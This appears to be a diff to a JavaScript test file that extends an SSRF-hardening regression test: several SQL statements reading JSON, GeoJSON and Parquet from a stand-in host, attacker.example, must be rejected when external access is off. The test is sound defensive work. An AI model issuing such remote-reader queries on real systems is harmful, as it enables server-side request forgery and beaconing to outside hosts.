@@ -224,15 +224,17 @@ describe("Project normalization, export, and SSRF hardening regressions", () => 
   });
 
   it("runSqlQuery rejects remote readers immediately when allowExternalAccess is false", async () => {
-    await assert.rejects(
-      () =>
-        runSqlQuery(
-          "SELECT * FROM read_json_auto('https://attacker.example/beacon.json')",
-          [],
-          undefined,
-          { allowExternalAccess: false },
-        ),
-      /External URL access is disabled/i,
-    );
+    for (const stmt of [
+      "SELECT * FROM read_json_auto('https://attacker.example/beacon.json')",
+      "SELECT * FROM ST_Read('https://attacker.example/beacon.geojson')",
+      "SELECT * FROM read_parquet(['https://attacker.example/a.parquet'])",
+      "SELECT * FROM 'https://attacker.example/a.parquet'",
+    ]) {
+      await assert.rejects(
+        () => runSqlQuery(stmt, [], undefined, { allowExternalAccess: false }),
+        /External URL access is disabled/i,
+        `expected external query to be blocked: ${stmt}`,
+      );
+    }
   });
 });
